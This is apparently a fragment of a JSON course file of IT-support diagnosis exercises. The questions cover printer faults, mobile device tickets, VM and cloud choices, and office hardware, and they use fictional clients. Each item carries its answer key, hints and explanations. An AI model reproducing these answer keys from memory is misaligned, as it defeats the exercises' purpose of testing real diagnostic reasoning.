+    "q": "PR-101: the same black line, in the same place, on every page. Which part is most likely at fault?",
+    "options": [
+     "The imaging drum: a scratch or debris on it marks every page in the same place",
+     "Low toner",
+     "The wrong printer driver",
+     "The paper tray"
+    ],
+    "answer": 0,
+    "where": "same thin black line",
+    "hint": "A mark that repeats in exactly the same place comes from something that touches every page the same way.",
+    "explain": "The drum carries the image to the paper, so a scratch or speck on it prints in the same spot every time. Replace or clean the drum unit.",
+    "notes": [
+     null,
+     "Low toner fades the whole page evenly; it doesn't draw one sharp line.",
+     "A wrong driver garbles the content; it doesn't add a clean line in one place.",
+     "The tray feeds paper. It doesn't put marks on the page."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "PR-102: toner rubs off the page. Which part has failed?",
+    "options": [
+     "The fuser, which heats and presses toner onto the paper",
+     "The imaging drum",
+     "The network card",
+     "The toner cartridge is too full"
+    ],
+    "answer": 0,
+    "where": "Toner comes off on my hand",
+    "hint": "Toner is powder until something melts it onto the paper. Which part does that?",
+    "explain": "The fuser melts toner into the paper. When it fails, the toner sits loose and smudges. The status page shows this fuser near its rated life, too.",
+    "notes": [
+     null,
+     "The drum puts toner on the page; bonding it is a later step.",
+     "The job printed, so the connection works.",
+     "There's no such fault: a full cartridge doesn't loosen toner."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "PR-103: pages full of text like %!PS-Adobe-3.0. What's wrong?",
+    "options": [
+     "The PC is using a PostScript driver, but this printer only speaks PCL: install the right driver",
+     "The toner is low",
+     "The fuser is failing",
+     "The network cable is loose"
+    ],
+    "answer": 0,
+    "where": "%!PS-Adobe-3.0",
+    "hint": "Compare the start of the garbled text with the language the status page says the printer understands.",
+    "explain": "%!PS-Adobe is how a PostScript file starts. A printer that only understands PCL prints that code as text. The right driver for the printer and the operating system fixes it.",
+    "notes": [
+     null,
+     "Low toner fades pages; it doesn't change what's printed.",
+     "A failing fuser smudges toner; the content would still be right.",
+     "A loose cable stops jobs arriving at all; these pages did arrive."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "PR-104: every page evenly pale. What's the first fix?",
+    "options": [
+     "Replace the toner cartridge",
+     "Replace the drum unit",
+     "Reinstall the printer driver",
+     "Clean the print heads"
+    ],
+    "answer": 0,
+    "where": "Toner (black):   3%",
+    "hint": "Check the consumables on the status page before replacing any parts.",
+    "explain": "Even fading across the whole page is the classic sign of a nearly empty toner cartridge, and the status page shows 3%.",
+    "notes": [
+     null,
+     "A drum problem shows as marks or patches, and this drum has life left.",
+     "The driver controls what's printed, not how dark it is.",
+     "Laser printers don't have print heads; that's inkjets."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "PR-105: 14 jobs waiting and the top one stuck since 08:12. What's the usual fix?",
+    "options": [
+     "Clear the stuck job and restart the print spooler service",
+     "Replace the toner",
+     "Restart every staff PC",
+     "Replace the fuser"
+    ],
+    "answer": 0,
+    "where": "Error - Printing",
+    "hint": "Every job is waiting behind one. What is holding the queue?",
+    "explain": "One job stuck in an error state blocks everything behind it. Cancel it, restart the spooler service on the print server, and the rest print.",
+    "notes": [
+     null,
+     "Toner wouldn't hold jobs in the server's queue; the printer never receives them.",
+     "The queue is on the server, so restarting PCs leaves it stuck.",
+     "The fuser can't be the cause: the jobs haven't reached the printer."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "PR-106: thin white gaps through the text from the inkjet. What should be done first?",
+    "options": [
+     "Run the print head cleaning and a nozzle check",
+     "Replace the toner",
+     "Replace the fuser",
+     "Turn on duplex printing"
+    ],
+    "answer": 0,
+    "where": "thin white gaps",
+    "hint": "Inkjets spray ink through tiny holes. What happens when some of them dry up?",
+    "explain": "Dried ink blocks some nozzles, so lines of the print are missing. The printer's head cleaning routine usually clears them; a nozzle check shows when it's fixed.",
+    "notes": [
+     null,
+     "Inkjets use ink, not toner.",
+     "Inkjets don't have a fuser; that's a laser part.",
+     "Duplex prints on both sides; it doesn't fix gaps."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "The status page says the fuser is at 198,400 of 200,000 pages. What should IT plan?",
+    "options": [
+     "Fit the maintenance kit (fuser and rollers) now, before it fails",
+     "Wait until it breaks",
+     "Replace the drum",
+     "Change the IP address"
+    ],
+    "answer": 0,
+    "where": "Replace maintenance kit soon",
+    "hint": "The printer is already warning about a part near the end of its rated life.",
+    "explain": "Laser printers count pages and ask for a maintenance kit (fuser, pickup rollers, pads) when parts near their rated life. Fitting it on time avoids smudging and jams.",
+    "notes": [
+     null,
+     "That means downtime and smudged pages, as in PR-102.",
+     "The drum has about 8,800 pages left; it's the fuser that's due.",
+     "The address has nothing to do with worn parts."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "PR-107: a borrower took someone else's printout from the tray. Which setting fixes this?",
+    "options": [
+     "Turn on secure printing: jobs wait until the owner signs in or badges at the printer",
+     "Turn on duplex printing",
+     "Move the printer to Wi-Fi",
+     "Raise the print quality"
+    ],
+    "answer": 0,
+    "where": "someone else's printed membership form",
+    "hint": "Look at the security line on the status page.",
+    "explain": "With secure (pull) printing, a job is held until its owner authenticates at the device, so nothing sits in the tray for anyone to take.",
+    "notes": [
+     null,
+     "Duplex saves paper; pages still wait in the tray.",
+     "The connection type doesn't change who collects the page.",
+     "Quality doesn't affect who picks the page up."
+    ]
+   }
+  ],
+  "simplification": "Simplified: one printer status page with the parts that matter here. A real device shows more counters, and some faults have more than one cause."
+ },
+ {
+  "id": "mobile-faults",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "lesson": "computer-anatomy",
+  "stage": "diagnose",
+  "title": "The phone and laptop pile",
+  "skill": "Diagnose laptop, phone and tablet faults, and set up mobile connectivity and MDM",
+  "card": "A bulging battery, a fussy port and a phone that won't stop popping up",
+  "intro": "Pellow & Finch (fictional) sent its field team's devices back to IT this week. Read the tickets and decide what each one needs.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Device tickets",
+   "text": "DEVICE TICKETS (extract)\nClient: Pellow & Finch Logistics (fictional), w/c 30 Nov 2026\nSimplified: one line of evidence per ticket; a real ticket has the full history.\n\nMD-201  Laptop, 3 years old\n        \"The case is bulging near the trackpad and the battery lasts 40 minutes.\"\n        Battery report: design capacity 54 Wh, full charge capacity 21 Wh\nMD-202  Phone\n        \"It only charges if I hold the cable at an angle.\"\n        Another cable does the same. Lint visible inside the port.\nMD-203  Tablet\n        \"Taps land in the wrong place and the pointer drifts on its own.\"\n        Corner of the glass cracked after a drop last week.\nMD-204  Phone\n        \"It's hot, the battery drains by lunch and adverts pop up on the\n        home screen.\" An app called 'Battery Booster Pro' was installed\n        from a link in a text message on Friday.\nMD-205  Laptop\n        \"Too slow with our route-planning software open.\"\n        8 GB RAM, 1 of 2 SODIMM slots in use, 92% memory in use.\nMD-206  New starter's own phone\n        \"I need work email on my phone.\" Policy: personal phones may hold\n        company data only if IT can wipe the company data if it's lost.\nMD-207  Phone, driver abroad\n        \"Maps and email crawl since Thursday.\" Text from the carrier:\n        You've used 100% of your 10 GB data allowance. Speeds reduced.\nMD-208  Bluetooth headset\n        \"The phone can't find it.\" The headset's light glows steadily;\n        the manual says it flashes blue and red in pairing mode."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "MD-201: a bulging case and 21 Wh left of 54. What should happen?",
+    "options": [
+     "Stop using it, power it off and replace the battery",
+     "Calibrate the battery by running it flat",
+     "Update the BIOS",
+     "Press the case flat and carry on"
+    ],
+    "answer": 0,
+    "where": "bulging near the trackpad",
+    "hint": "A lithium-ion cell that has swollen is a fire risk, not just a short runtime.",
+    "explain": "A swollen battery can catch fire and is already pushing on the case. Take the laptop out of use and fit the correct replacement battery.",
+    "notes": [
+     null,
+     "Calibration fixes a wrong reading; it can't shrink a swollen cell, and draining it adds risk.",
+     "Firmware can't repair a physically damaged cell.",
+     "Pressing on a swollen cell can puncture it and start a fire."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-202: charges only at an angle, with lint in the port. What's the fix?",
+    "options": [
+     "Power it off and carefully clear the port, then test; repair the port if it still fails",
+     "Factory reset the phone",
+     "Replace the battery",
+     "Turn off Bluetooth"
+    ],
+    "answer": 0,
+    "where": "Lint visible inside the port",
+    "hint": "Another cable does the same, so look at what the cable plugs into.",
+    "explain": "Lint packed into a charging port stops the plug seating fully, so it only makes contact at an angle. Clean it with a non-metal tool; if it still fails, the port is damaged and needs repair.",
+    "notes": [
+     null,
+     "Software doesn't decide whether a plug makes contact.",
+     "A worn battery charges fine; it just doesn't last.",
+     "Bluetooth has nothing to do with the charging port."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-203: taps land in the wrong place after a drop. Which part is most likely damaged?",
+    "options": [
+     "The digitizer, the touch layer under the cracked glass",
+     "The SIM card",
+     "The battery",
+     "The camera"
+    ],
+    "answer": 0,
+    "where": "Corner of the glass cracked",
+    "hint": "Which part turns a touch into a position on the screen?",
+    "explain": "The digitizer senses touches. Cracked glass often damages it, so touches register in the wrong place or by themselves. Recalibration may help a little; a damaged digitizer needs replacing.",
+    "notes": [
+     null,
+     "The SIM is for the mobile network; it doesn't sense touch.",
+     "Battery faults show as runtime or charging problems.",
+     "The camera isn't used for touch."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-204: heat, battery drain and pop-up adverts after a 'Battery Booster' app from a text link. What is it?",
+    "options": [
+     "Malware: remove the app, scan the phone, and reset it if the pop-ups continue",
+     "A worn battery that needs replacing",
+     "A weak Wi-Fi signal",
+     "A faulty screen"
+    ],
+    "answer": 0,
+    "where": "Battery Booster Pro",
+    "hint": "Look at what changed on Friday and where it came from.",
+    "explain": "Apps installed from links in texts are a common way in. Pop-ups, heat and drain together point to something running in the background. Remove it, scan, and restore or reset if needed; report it too.",
+    "notes": [
+     null,
+     "A worn battery drains faster but doesn't show adverts.",
+     "A weak signal costs a little battery; it doesn't create pop-ups.",
+     "The screen shows the adverts; it doesn't cause them."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-205: 92% memory in use with one of two SODIMM slots free. What upgrade helps most?",
+    "options": [
+     "Add a matching SODIMM in the free slot",
+     "Add a full-size DIMM",
+     "Replace the battery",
+     "Fit a faster Wi-Fi card"
+    ],
+    "answer": 0,
+    "where": "1 of 2 SODIMM slots in use",
+    "hint": "The laptop is short of memory, and there's room for more of the laptop kind.",
+    "explain": "Laptops take SODIMMs, the smaller memory modules. A matching module in the free slot doubles the memory and often lets the two run as a dual-channel pair.",
+    "notes": [
+     null,
+     "Full-size DIMMs are for desktops; they won't fit a laptop slot.",
+     "The battery doesn't affect how much memory there is.",
+     "Wi-Fi speed doesn't help a laptop that has run out of memory."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-206: a personal phone needs work email, and IT must be able to wipe company data. What should IT use?",
+    "options": [
+     "Enrol the phone in MDM with a BYOD profile that keeps company data separate",
+     "Just add the email account",
+     "Turn on location services",
+     "Give the starter a data cap"
+    ],
+    "answer": 0,
+    "where": "IT can wipe the company data",
+    "hint": "The policy needs IT to control company data on a phone the company doesn't own.",
+    "explain": "Mobile device management enforces policies (a passcode, encryption) and can remove company apps and data from an enrolled device without touching personal photos.",
+    "notes": [
+     null,
+     "That gives IT no way to wipe the company data, which the policy requires.",
+     "Location helps find a phone; it doesn't control its data.",
+     "A data cap limits mobile data; it doesn't protect anything."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-207: everything crawls since Thursday. What explains it?",
+    "options": [
+     "The data allowance is used up, so the carrier has reduced the speed",
+     "The phone has malware",
+     "The SIM card is broken",
+     "Bluetooth is off"
+    ],
+    "answer": 0,
+    "where": "100% of your 10 GB data allowance",
+    "hint": "Read the carrier's text.",
+    "explain": "Once a data cap is reached, many carriers slow the connection until the allowance renews. Recognising data caps, and using Wi-Fi or a bigger plan, is part of supporting mobile users.",
+    "notes": [
+     null,
+     "Nothing here points to malware; the carrier said what happened.",
+     "A broken SIM gives no service at all, not slow service.",
+     "Bluetooth isn't used for maps or email."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "MD-208: the phone can't find the headset. What should the user do first?",
+    "options": [
+     "Put the headset into pairing mode so its light flashes, then search for it on the phone",
+     "Restart the phone's mobile data",
+     "Install a new SIM",
+     "Turn on the phone's hotspot"
+    ],
+    "answer": 0,
+    "where": "flashes blue and red in pairing mode",
+    "hint": "Compare the light now with what the manual says it does when it can be found.",
+    "explain": "A Bluetooth device only shows up to a phone when it's in pairing mode. Then: find it, enter a PIN if asked, and test that it works.",
+    "notes": [
+     null,
+     "Mobile data has nothing to do with Bluetooth pairing.",
+     "The SIM is for the phone network, not accessories.",
+     "A hotspot shares the phone's internet over Wi-Fi; headsets pair over Bluetooth."
+    ]
+   }
+  ],
+  "simplification": "Simplified: one line of evidence per ticket. Real diagnosis checks more, and some repairs (a swollen battery, a port) go to a technician or the maker."
+ },
+ {
+  "id": "vm-or-cloud",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "lesson": "cloud",
+  "title": "VM, container or cloud?",
+  "skill": "Match each request to a virtual machine, a container or a cloud service model, and read cloud bills",
+  "card": "An old app, a risky attachment and a website that gets busy",
+  "intro": "Larkspur Design (fictional), 30 staff, sent IT its wish list for next year. Decide what each request needs.",
+  "artifact": {
+   "kind": "doc",
+   "name": "IT wish list and last month's cloud bill",
+   "text": "IT WISH LIST 2027 (extract)\nClient: Larkspur Design (fictional), 30 staff\nSimplified: products named only where a choice depends on them.\n\nW1  Accounts still use an old invoicing program that only runs on\n    Windows 7. The last Windows 7 PC is failing.\nW2  Security wants to open suspicious attachments without risking a\n    real PC, and undo everything afterwards.\nW3  The new server will run VMware ESXi directly on the hardware.\n    The designer's laptop runs Oracle VirtualBox on Windows 11.\nW4  Developers want each app packaged with its libraries, starting in\n    seconds and sharing the host's operating system kernel.\nW5  Email and office apps: the provider should run everything; staff\n    just sign in with a browser.\nW6  Rent virtual servers by the hour; IT installs and patches the\n    operating system itself.\nW7  Developers upload code only; the provider runs the operating\n    system and the runtime.\nW8  Client files stay in the office's own server room; the public\n    website runs in a public cloud; the two are linked.\nW9  The shop website gets 20 times its usual visitors in the January\n    sale, then drops back.\n\nCLOUD BILL, NOVEMBER 2026 (extract)\n  Storage, 2 TB stored                  GBP   38.00\n  Data transfer in (ingress), 900 GB    GBP    0.00\n  Data transfer out (egress), 1.6 TB    GBP  112.00\n\nERROR ON THE NEW LAPTOP'S VIRTUALBOX\n  VT-x is disabled in the BIOS for all CPU modes."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "W1: an invoicing program that only runs on Windows 7. What keeps it running once the old PC dies?",
+    "options": [
+     "Run Windows 7 in a virtual machine, kept off the internet because it gets no security updates",
+     "Install it on Windows 11 and hope",
+     "Move it into a container on Linux",
+     "Buy a SaaS invoicing service and lose the old records"
+    ],
+    "answer": 0,
+    "where": "only runs on",
+    "hint": "The program needs its old operating system. What can give it one without old hardware?",
+    "explain": "A virtual machine can run a legacy operating system on modern hardware. Because Windows 7 gets no updates, isolate the VM from the internet and other systems.",
+    "notes": [
+     null,
+     "It only runs on Windows 7, so it may not work at all on 11.",
+     "Containers share the host's kernel; they can't run a Windows 7 program on Linux.",
+     "That may come later, but it doesn't keep the existing program and records working."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "W2: open suspicious attachments safely and undo everything. What fits?",
+    "options": [
+     "A sandbox VM, isolated from the network, reset from a snapshot after each use",
+     "The analyst's own laptop with antivirus on",
+     "A shared file server",
+     "A container that shares the host's files"
+    ],
+    "answer": 0,
+    "where": "undo everything afterwards",
+    "hint": "Which kind of machine can be thrown away and restored to a clean state?",
+    "explain": "A VM used as a sandbox keeps the attachment away from real systems; a snapshot puts it back to clean afterwards. Keep it off the network so nothing escapes.",
+    "notes": [
+     null,
+     "Antivirus misses new malware, and that laptop holds real data.",
+     "That would spread whatever the attachment does to shared files.",
+     "Sharing the host's files defeats the isolation the request asks for."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "W3: which hypervisor types are these?",
+    "options": [
+     "ESXi on the server is Type 1 (bare metal); VirtualBox on the laptop is Type 2 (hosted)",
+     "Both are Type 1",
+     "Both are Type 2",
+     "ESXi is Type 2; VirtualBox is Type 1"
+    ],
+    "answer": 0,
+    "where": "directly on the hardware",
+    "hint": "One runs straight on the hardware; the other runs as an app on Windows.",
+    "explain": "A Type 1 hypervisor such as ESXi or Hyper-V runs directly on the hardware. A Type 2 such as VirtualBox runs as an application on a normal operating system.",
+    "notes": [
+     null,
+     "VirtualBox runs on top of Windows 11, which makes it hosted.",
+     "ESXi runs directly on the server's hardware.",
+     "That's the wrong way round."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "W4: packaged apps that start in seconds and share the host's kernel. What are they asking for?",
+    "options": [
+     "Containers",
+     "A virtual machine per app",
+     "Software as a service",
+     "A Type 1 hypervisor"
+    ],
+    "answer": 0,
+    "where": "sharing the host's operating system",
+    "hint": "Which option doesn't carry a whole operating system for each app?",
+    "explain": "Containers package an app with what it needs but share the host's kernel, so they're small and start fast. A VM carries a full guest operating system.",
+    "notes": [
+     null,
+     "Each VM runs a whole guest operating system, so it starts slower and is heavier.",
+     "SaaS is someone else's finished application, not a way to package your own.",
+     "A hypervisor runs VMs; it isn't the packaging they describe."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "W5, W6 and W7: which service models are these, in order?",
+    "options": [
+     "SaaS, IaaS, PaaS",
+     "IaaS, SaaS, PaaS",
+     "PaaS, IaaS, SaaS",
+     "SaaS, PaaS, IaaS"
+    ],
+    "answer": 0,
+    "where": "IT installs and patches the",
+    "hint": "Ask who looks after the operating system in each one.",
+    "explain": "SaaS: the provider runs the whole application (W5). IaaS: you rent the servers and manage the operating system (W6). PaaS: you bring the code; the provider runs the platform (W7).",
+    "notes": [
+     null,
+     "In W5 the provider runs everything, which is software as a service, not infrastructure.",
+     "W7 is the one where you only bring code; W5 is a finished app.",
+     "In W6 IT patches the operating system, so that's infrastructure, not platform."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "W8: own server room for client files, public cloud for the website, linked together. Which deployment model?",
+    "options": [
+     "Hybrid cloud",
+     "Community cloud",
+     "Public cloud only",
+     "Private cloud only"
+    ],
+    "answer": 0,
+    "where": "the two are linked",
+    "hint": "Count where things run, and whether the places are joined up.",
+    "explain": "Hybrid combines private (their own server room) and public cloud, linked so they work together.",
+    "notes": [
+     null,
+     "A community cloud is shared by several organisations with common needs.",
+     "The client files stay in their own server room, so it's not public only.",
+     "The website runs in a public cloud, so it's not private only."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "W9: 20 times the visitors in January, then back to normal. Which cloud characteristic do they need?",
+    "options": [
+     "Elasticity: capacity grows and shrinks with demand",
+     "Multitenancy",
+     "File synchronisation",
+     "A community cloud"
+    ],
+    "answer": 0,
+    "where": "20 times its usual visitors",
+    "hint": "They want more for a few weeks, then less again.",
+    "explain": "Elasticity adds resources when demand rises and releases them after, so they pay for the peak only while it lasts.",
+    "notes": [
+     null,
+     "Multitenancy is many customers sharing infrastructure; it doesn't add capacity.",
+     "File sync keeps files the same across devices.",
+     "That's a deployment model, not a way to handle a busy month."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "The November bill: why is data transfer out £112 when transfer in is free?",
+    "options": [
+     "The provider meters egress (data leaving its network) and charges for it; ingress is often free",
+     "It's a billing error",
+     "Storage is charged twice",
+     "Ingress is charged by the hour"
+    ],
+    "answer": 0,
+    "where": "Data transfer out (egress)",
+    "hint": "Compare the two transfer lines.",
+    "explain": "Metered utilisation: many providers charge little or nothing for data coming in but charge for data going out. Moving lots of data out of a cloud can cost more than storing it.",
+    "notes": [
+     null,
+     "It matches how providers commonly price transfer.",
+     "Storage is its own line at £38.",
+     "The ingress line is £0.00, so it isn't charged here at all."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "The laptop's VirtualBox says VT-x is disabled. What should IT do?",
+    "options": [
+     "Turn on hardware virtualization (Intel VT-x) in the laptop's BIOS/UEFI settings",
+     "Add more RAM",
+     "Reinstall Windows",
+     "Switch to a container"
+    ],
+    "answer": 0,
+    "where": "VT-x is disabled",
+    "hint": "The error says where the setting lives.",
+    "explain": "Hypervisors need the CPU's virtualization support, which is often off by default. It's switched on in the firmware settings.",
+    "notes": [
+     null,
+     "Memory helps VMs run well, but it doesn't switch the CPU feature on.",
+     "The setting is in the firmware, not in Windows.",
+     "A container can't stand in here: VirtualBox runs full virtual machines, and that needs the CPU feature on."
+    ]
+   }
+  ],
+  "simplification": "Simplified: a short wish list and one bill extract. Real pricing varies by provider and region; the point is that egress is metered.",
+  "visual": {
+   "kind": "explainer",
+   "name": "shared",
+   "why": "Before you choose, see who looks after each layer in each kind of cloud. The line moves; your data never does."
+  }
+ },
+ {
+  "id": "kit-the-office",
+  "kind": "doc",
+  "category": "IT support",
+  "track": "IT support",
+  "minutes": 8,
+  "lesson": "computer-anatomy",
+  "also": [
+   "networking"
+  ],
+  "title": "Kit out the new office",
+  "skill": "Choose displays, mobile accessories and connections, and name internet connection and network types",
+  "card": "Screens, docks, a farm with no fibre and a dozen requests",
+  "intro": "Wrenfield & Co (fictional) is opening a design studio and a farm-shop office. Read the requests and choose what each one needs.",
+  "artifact": {
+   "kind": "doc",
+   "name": "Purchase requests",
+   "text": "PURCHASE REQUESTS (extract)\nClient: Wrenfield & Co (fictional), new sites, Dec 2026\nSimplified: one line per request; product names left out on purpose.\n\nK-301  Design studio: monitors for photo editing. Colours must stay\n       accurate when two people look from different angles.\nK-302  Design studio: a monitor for the video editor, who sees blur\n       when footage scrolls quickly.\nK-303  Hot desks: staff bring USB-C laptops and want one cable at the\n       desk for charging, two monitors, a keyboard and wired network.\nK-304  Shop tills: customers pay by tapping their phone on the card\n       reader.\nK-305  Delivery van: the driver's tablet needs internet away from Wi-Fi\n       and has no SIM; the driver's phone has signal.\nK-306  Farm-shop office: no fibre, no cable and no phone line reach the\n       site. A local provider offers a radio link from a mast 4 km away.\nK-307  Farm-shop office fallback if the radio link is down: anything\n       that works almost anywhere with a view of the sky.\nK-308  Studio: link the studio's network to head office 60 miles away\n       so staff can use the file server there.\nK-309  Studio: give the two editing servers fast shared disk storage\n       on its own dedicated network.\nK-310  Studio reception: a screen that shows deep blacks in a dim room;\n       each pixel should make its own light."
+  },
+  "steps": [
+   {
+    "type": "choice",
+    "q": "K-301: accurate colours from different angles. Which panel type?",
+    "options": [
+     "IPS",
+     "TN",
+     "A higher refresh rate on any panel",
+     "A CCFL backlight"
+    ],
+    "answer": 0,
+    "where": "different angles",
+    "hint": "Some LCD panels shift colour when you look from the side.",
+    "explain": "IPS panels keep colour and contrast steady across wide viewing angles, which is why they're used for photo and design work.",
+    "notes": [
+     null,
+     "TN is fast and cheap but its colours shift when viewed from an angle.",
+     "Refresh rate is about motion, not colour accuracy.",
+     "That's an old backlight type, not a panel type."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-302: blur when footage scrolls quickly. Which attribute matters most?",
+    "options": [
+     "Refresh rate",
+     "Colour gamut",
+     "Pixel density",
+     "Screen size"
+    ],
+    "answer": 0,
+    "where": "when footage scrolls quickly",
+    "hint": "Blur in motion is about how often the picture changes each second.",
+    "explain": "The refresh rate, in hertz, is how many times a second the screen redraws. A higher rate shows fast motion more smoothly.",
+    "notes": [
+     null,
+     "Gamut is the range of colours, not how motion looks.",
+     "Density is sharpness at a given size.",
+     "A bigger screen doesn't redraw faster."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-303: one cable for charging, two monitors, a keyboard and wired network. What goes on each hot desk?",
+    "options": [
+     "A USB-C docking station",
+     "A port replicator with no power delivery",
+     "A Bluetooth keyboard",
+     "An NFC reader"
+    ],
+    "answer": 0,
+    "where": "one cable at the",
+    "hint": "They want power, video, USB and network through one plug.",
+    "explain": "A USB-C (or Thunderbolt) dock passes power, video, USB and Ethernet over the one cable, so staff plug in once.",
+    "notes": [
+     null,
+     "It adds ports but can't charge the laptop, and the request needs charging too.",
+     "That covers the keyboard only.",
+     "NFC is for tapping at a few centimetres, not desk peripherals."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-304: customers tap a phone on the reader to pay. Which technology is that?",
+    "options": [
+     "NFC (near-field communication)",
+     "Bluetooth",
+     "Wi-Fi Direct",
+     "Lightning"
+    ],
+    "answer": 0,
+    "where": "tapping their phone",
+    "hint": "It only works at a few centimetres.",
+    "explain": "NFC works over a few centimetres, which suits tap-to-pay: the phone has to be held right at the reader.",
+    "notes": [
+     null,
+     "Bluetooth works over metres and pairs devices, not tap payments.",
+     "That links devices across a room.",
+     "Lightning is a cable connector."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-305: the tablet has no SIM, but the driver's phone has signal. How does the tablet get online?",
+    "options": [
+     "Tether it to the phone or use the phone's hotspot",
+     "Pair it to the van's radio",
+     "Plug it into a docking station",
+     "Turn on NFC"
+    ],
+    "answer": 0,
+    "where": "the driver's phone has signal",
+    "hint": "One device has a mobile connection the other could share.",
+    "explain": "Tethering or a mobile hotspot shares the phone's cellular data with the tablet over Wi-Fi, USB or Bluetooth.",
+    "notes": [
+     null,
+     "The van's radio doesn't give internet.",
+     "A dock adds ports at a desk; there's no desk in a van.",
+     "NFC doesn't carry an internet connection."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-306: a radio link from a local provider's mast 4 km away. What connection type is that?",
+    "options": [
+     "A wireless internet service provider (WISP)",
+     "DSL",
+     "Cable",
+     "Satellite"
+    ],
+    "answer": 0,
+    "where": "radio link from a mast",
+    "hint": "It's fixed wireless from a nearby tower, run by a local provider.",
+    "explain": "A WISP delivers internet by radio from a mast to an antenna on the building. It suits rural sites without fibre, cable or phone lines.",
+    "notes": [
+     null,
+     "DSL needs a phone line, and none reaches the site.",
+     "Cable needs the provider's coaxial network.",
+     "Satellite links to space, not a mast 4 km away."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-307: a fallback that works almost anywhere with a view of the sky. Which type?",
+    "options": [
+     "Satellite",
+     "Fibre",
+     "DSL",
+     "Cable"
+    ],
+    "answer": 0,
+    "where": "a view of the sky",
+    "hint": "Which connection only needs the sky, not cables?",
+    "explain": "Satellite needs no cables to the site, only a clear view of the sky. Latency is higher than wired links, but it works almost anywhere.",
+    "notes": [
+     null,
+     "Fibre needs a cable run to the site, which it doesn't have.",
+     "DSL needs a phone line.",
+     "Cable needs the provider's network to reach the site."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-308: link the studio to head office 60 miles away. What kind of network joins the two sites?",
+    "options": [
+     "A wide area network (WAN)",
+     "A personal area network (PAN)",
+     "A storage area network (SAN)",
+     "A wireless LAN"
+    ],
+    "answer": 0,
+    "where": "60 miles away",
+    "hint": "Think about the distance between the two places.",
+    "explain": "A WAN links networks in different places, across towns or countries, often over the internet with a VPN or a leased line.",
+    "notes": [
+     null,
+     "A PAN covers one person's devices, a metre or two.",
+     "A SAN connects servers to storage, usually in one room.",
+     "A WLAN is Wi-Fi within one site."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-309: fast shared disk storage for two servers on its own network. What is it?",
+    "options": [
+     "A storage area network (SAN)",
+     "A metropolitan area network (MAN)",
+     "A personal area network (PAN)",
+     "A WAN"
+    ],
+    "answer": 0,
+    "where": "fast shared disk storage",
+    "hint": "It's a network whose only job is storage.",
+    "explain": "A SAN is a dedicated network that gives servers fast block-level access to shared storage, separate from the office network.",
+    "notes": [
+     null,
+     "A MAN spans a town or city.",
+     "A PAN is one person's devices.",
+     "A WAN links distant sites; this is two servers in one studio."
+    ]
+   },
+   {
+    "type": "choice",
+    "q": "K-310: deep blacks in a dim room, each pixel making its own light. Which display type?",
+    "options": [
+     "OLED",
+     "Mini-LED",
+     "TN LCD",
+     "IPS LCD"
+    ],
+    "answer": 0,
+    "where": "each pixel should make its own light",
+    "hint": "Which type has no backlight at all?",
+    "explain": "OLED pixels emit their own light and switch fully off for black, so contrast is very high. Every LCD, Mini-LED included, needs a backlight.",
+    "notes": [
+     null,
+     "Mini-LED is an LCD with a backlight of many small LEDs; the pixels don't make light.",
+     "Every LCD, TN included, needs a backlight.",
+     "IPS is still an LCD with a backlight."
+    ]
+   }
+  ],
+  "simplification": "Simplified: one line per request. Real buying also weighs cost, warranty and what the provider can actually deliver to the site."
  }
 ]
